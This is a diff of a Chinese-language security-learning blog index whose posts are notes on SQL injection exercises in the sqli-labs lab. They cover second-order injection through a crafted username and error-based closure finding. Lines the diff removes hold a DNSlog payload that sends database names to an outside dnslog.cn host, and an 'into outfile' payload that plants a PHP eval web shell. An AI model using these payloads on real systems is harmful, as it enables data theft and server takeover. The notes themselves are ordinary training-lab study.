@@ -77,6 +77,105 @@
       <div class="outer">
         <section id="main">
   
+    <article id="post-SQL的二次注入" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/12/SQL%E7%9A%84%E4%BA%8C%E6%AC%A1%E6%B3%A8%E5%85%A5/" class="article-date">
+  <time class="dt-published" datetime="2026-12-12T03:30:03.000Z" itemprop="datePublished">2026-12-12</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/12/SQL%E7%9A%84%E4%BA%8C%E6%AC%A1%E6%B3%A8%E5%85%A5/">SQL的二次注入</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h1 id="一-SQL的二次注入"><a href="#一-SQL的二次注入" class="headerlink" title="一.SQL的二次注入"></a>一.SQL的二次注入</h1><h2 id="1-原理"><a href="#1-原理" class="headerlink" title="1.原理"></a>1.原理</h2><p>对于第一次登录时</p>
+<p><img src="https://toast145145.github.io/images/image-20261212113739247.png" alt="image-20261212113739247"></p>
+<p>系统通过使用mysql_escape_string，来将单引号、双引号、反斜杠、空字符转义掉，使注册的地方没有注入点</p>
+<p><img src="https://toast145145.github.io/images/image-20261212114225727.png" alt="image-20261212114225727"></p>
+<p>但是在改密码时，对敏感字符没有进行转义</p>
+<p>则注入点产生在改密码这里</p>
+<h2 id="2-less24实操"><a href="#2-less24实操" class="headerlink" title="2.less24实操"></a>2.less24实操</h2><p><img src="https://toast145145.github.io/images/image-20261212114410327.png" alt="image-20261212114410327"></p>
+<p>1.新建一个用户，用一个想渗透的用户名在后面加上‘#，在写上密码，上交。此时在数据库里时已经转义的用户名（埋雷）</p>
+<p>2.返回桌面，登录新账号</p>
+<p><img src="https://toast145145.github.io/images/image-20261212115301754.png" alt="image-20261212115301754"></p>
+<p>第一行随便填，后面两行就是改成新的密码</p>
+<p><img src="https://toast145145.github.io/images/image-20261212115509708.png" alt="image-20261212115509708"></p>
+<p>再返回桌面上，将要渗透的用户名填上，再加上刚改的密码就进入了</p>
+<p><img src="https://toast145145.github.io/images/image-20261212115706842.png" alt="image-20261212115706842"></p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://toast145145.github.io/2026/12/12/SQL%E7%9A%84%E4%BA%8C%E6%AC%A1%E6%B3%A8%E5%85%A5/" data-id="cmxjvw364000diwth8mnlfsfc" data-title="SQL的二次注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-sql题目" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/12/sql%E9%A2%98%E7%9B%AE/" class="article-date">
+  <time class="dt-published" datetime="2026-12-12T01:50:30.000Z" itemprop="datePublished">2026-12-12</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/12/sql%E9%A2%98%E7%9B%AE/">sql题目</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h1 id="一-less18"><a href="#一-less18" class="headerlink" title="一.less18"></a>一.less18</h1><p><img src="https://toast145145.github.io/images/image-20261212095117448.png" alt="image-20261212095117448"></p>
+<p>通过报错来看是什么闭合是什么符号#通过’10.42.58.103‘,’admin’)’看出是<img src="https://toast145145.github.io/images/image-20261212095350536.png" alt="image-20261212095350536"></p>
+<p>即可</p>
+<p><img src="https://toast145145.github.io/images/image-20261212095727308.png" alt="image-20261212095727308"></p>
+<p>#在使用报错注入时要将单引号删去，不如无法识别</p>
+<p><img src="https://toast145145.github.io/images/image-20261212100651706.png" alt="image-20261212100651706"></p>
+<p>#注意括号是右括号比左括号少一个</p>
+<h1 id="2-less19"><a href="#2-less19" class="headerlink" title="2.less19"></a>2.less19</h1><p><img src="https://toast145145.github.io/images/image-20261212101839368.png" alt="image-20261212101839368"></p>
+<p>看报错要专门找最外面的是什么符号，比如说这题是单引号，就要将最后面的单引号给删掉</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://toast145145.github.io/2026/12/12/sql%E9%A2%98%E7%9B%AE/" data-id="cmxjvw366000niwthb7ns9yes" data-title="sql题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
     <article id="post-SQL的空格过滤绕过" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
   <div class="article-meta">
     <a href="/2026/12/10/SQL%E7%9A%84%E7%A9%BA%E6%A0%BC%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" class="article-date">
@@ -102,7 +201,7 @@
         <h1 id="一-SQL的空格过滤绕过"><a href="#一-SQL的空格过滤绕过" class="headerlink" title="一.SQL的空格过滤绕过"></a>一.SQL的空格过滤绕过</h1><h2 id="1-源代码"><a href="#1-源代码" class="headerlink" title="1.源代码"></a>1.源代码</h2><p><img src="https://toast145145.github.io/images/image-20261210205740672.png" alt="image-20261210205740672"></p>
 <p>还有空格也被过滤了</p>
 <h2 id="2-方法"><a href="#2-方法" class="headerlink" title="2.方法"></a>2.方法</h2><p>1）+</p>
-<p>2）<img src="C:\Users\Toast\AppData\Roaming\Typora\typora-user-images\image-20261210223104938.png" alt="image-20261210223104938"></p>
+<p>2）<img src="https://toast145145.github.io/images/image-20261210223104938.png" alt="image-20261210223104938"></p>
 <p>3）&#x2F;* *&#x2F;（多行注释）</p>
 <p>4）||（or语句将其过滤）</p>
 <p>5）报错注入（实在要空格时，使用||）</p>
@@ -118,7 +217,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/10/SQL%E7%9A%84%E7%A9%BA%E6%A0%BC%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" data-id="cmxhnnfw2000h60th6mxz3aut" data-title="SQL的空格过滤绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/10/SQL%E7%9A%84%E7%A9%BA%E6%A0%BC%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" data-id="cmxjvw365000hiwthdk100t97" data-title="SQL的空格过滤绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -163,7 +262,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/10/SQL%E7%9A%84and%E5%92%8Cor%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" data-id="cmxhnnfw0000960th1qhs9d9p" data-title="SQL的and和or过滤绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/10/SQL%E7%9A%84and%E5%92%8Cor%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" data-id="cmxjvw3640009iwth2yzrdvwj" data-title="SQL的and和or过滤绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -220,7 +319,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/" data-id="cmxhnnfvz000460th944td2ld" data-title="SQL注入过滤注释符绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/" data-id="cmxjvw3620004iwth2lu487g4" data-title="SQL注入过滤注释符绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -273,7 +372,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/" data-id="cmxhnnfw1000b60th23ik1uyj" data-title="SQL的HTTPcookie注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/" data-id="cmxjvw364000biwthc377dqn9" data-title="SQL的HTTPcookie注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -318,7 +417,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84HTTP%E5%A4%B4referer/" data-id="cmxhnnfvz000660thf6ud5awn" data-title="SQL的HTTP头referer" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84HTTP%E5%A4%B4referer/" data-id="cmxjvw3630006iwth13wp692r" data-title="SQL的HTTP头referer" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -369,7 +468,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84HTTP%E5%A4%B4uagent%E6%B3%A8%E5%85%A5/" data-id="cmxhnnfvz000560th4n5f1q12" data-title="SQL的HTTP头uagent注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84HTTP%E5%A4%B4uagent%E6%B3%A8%E5%85%A5/" data-id="cmxjvw3630008iwth6kzcbn2x" data-title="SQL的HTTP头uagent注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -415,7 +514,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84POST-%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" data-id="cmxhnnfw0000860thhb9rfjsh" data-title="SQL的POST 报错注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84POST-%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" data-id="cmxjvw364000aiwthe1kr2qtj" data-title="SQL的POST 报错注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -484,102 +583,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84POST-union%E6%B3%A8%E5%85%A5/" data-id="cmxhnnfw0000760th2gpt0t8f" data-title="SQL的POST union注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-SQL的DNSlog手动注入" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/12/07/SQL%E7%9A%84DNSlog%E6%89%8B%E5%8A%A8%E6%B3%A8%E5%85%A5/" class="article-date">
-  <time class="dt-published" datetime="2026-12-07T02:28:54.000Z" itemprop="datePublished">2026-12-07</time>
-</a>
-    
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/12/07/SQL%E7%9A%84DNSlog%E6%89%8B%E5%8A%A8%E6%B3%A8%E5%85%A5/">SQL的DNSlog手动注入</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <h1 id="一-DNSlog手动注入"><a href="#一-DNSlog手动注入" class="headerlink" title="一.DNSlog手动注入"></a>一.DNSlog手动注入</h1><h2 id="信息："><a href="#信息：" class="headerlink" title="信息："></a>信息：</h2><p>a.load_file是读取服务器本地的文件内容</p>
-<p>b.<a target="_blank" rel="noopener" href="http://www.dnslog.cn/">DNSLog Platform</a>这个是给随机三级子域名</p>
-<p><img src="https://toast145145.github.io/images/image-20261207105117074.png" alt="image-20261207105117074"></p>
-<h2 id="格式："><a href="#格式：" class="headerlink" title="格式："></a>格式：</h2><p>?id&#x3D;1 and (select load_file(concat(“&#x2F;&#x2F;“,(select database()),“.x90dib.dnslog.cn&#x2F;benben.file”)))#最后面的是信息b中给的随机三级子域名，加上一个文件名（随便）</p>
-<p>#因为不用concat的话，系统会将后面的全部作为字符串，起不到搜索的功能，所以使用concat来连接三个，</p>
-<p>#注意要在x90dib.dnslog.cn&#x2F;benben.file前面加上.再加上双引号</p>
-<p>然后回到.[DNSLog Platform](<a target="_blank" rel="noopener" href="http://www.dnslog.cn/%E7%82%B9refesh">http://www.dnslog.cn/点refesh</a> record</p>
-<p><img src="https://toast145145.github.io/images/image-20261207105853602.png" alt="image-20261207105853602"></p>
-<p>发现在三级子域名前面就是搜索内容</p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/07/SQL%E7%9A%84DNSlog%E6%89%8B%E5%8A%A8%E6%B3%A8%E5%85%A5/" data-id="cmxhnnfw0000a60thdqrbak4n" data-title="SQL的DNSlog手动注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-SQL的注入文件上传" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/12/07/SQL%E7%9A%84%E6%B3%A8%E5%85%A5%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" class="article-date">
-  <time class="dt-published" datetime="2026-12-07T01:56:01.000Z" itemprop="datePublished">2026-12-07</time>
-</a>
-    
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/12/07/SQL%E7%9A%84%E6%B3%A8%E5%85%A5%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/">SQL的注入文件上传</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <h1 id="一-SQL的注入文件上传"><a href="#一-SQL的注入文件上传" class="headerlink" title="一.SQL的注入文件上传"></a>一.SQL的注入文件上传</h1><p>1.信息：</p>
-<p>a.select into outfile是将select查询的内容，写到数据库服务器本地磁盘文件</p>
-<p>b.一个话木马   ‘&lt;php @eval($_POST[“password”]);?&gt;’</p>
-<p>2.less7</p>
-<p>(1)因为无报错理由，使用?id&#x3D;1’ and 1&#x3D;5看结果，如果是错误就是这个闭合符</p>
-<p>最终找到是‘））</p>
-<p>（2)再输入?id&#x3D;1’)) union select 1,2,”&lt;php @eval($_POST[‘an’]);?&gt;” into outfile”D:\phpstudy_pro\WWW\an.php–+#想看看对不对，可以在D:\phpstudy_pro\WWW找一下有没有an.php</p>
-<p>（3）到蚁剑上加上<img src="https://toast145145.github.io/images/image-20261207102206307.png" alt="image-20261207102206307"></p>
-<p>密码是信息b中的password位置的</p>
-<p>打开就可以了</p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/07/SQL%E7%9A%84%E6%B3%A8%E5%85%A5%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" data-id="cmxhnnfw1000f60th2u6v8nn8" data-title="SQL的注入文件上传" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84POST-union%E6%B3%A8%E5%85%A5/" data-id="cmxjvw3630007iwthe1xlagxz" data-title="SQL的POST union注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -641,6 +645,14 @@
       <ul>
         
           <li>
+            <a href="/2026/12/12/SQL%E7%9A%84%E4%BA%8C%E6%AC%A1%E6%B3%A8%E5%85%A5/">SQL的二次注入</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/12/sql%E9%A2%98%E7%9B%AE/">sql题目</a>
+          </li>
+        
+          <li>
             <a href="/2026/12/10/SQL%E7%9A%84%E7%A9%BA%E6%A0%BC%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/">SQL的空格过滤绕过</a>
           </li>
         
@@ -650,14 +662,6 @@
         
           <li>
             <a href="/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/">SQL注入过滤注释符绕过</a>
-          </li>
-        
-          <li>
-            <a href="/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/">SQL的HTTPcookie注入</a>
-          </li>
-        
-          <li>
-            <a href="/2026/12/09/SQL%E7%9A%84HTTP%E5%A4%B4referer/">SQL的HTTP头referer</a>
           </li>
         
       </ul>
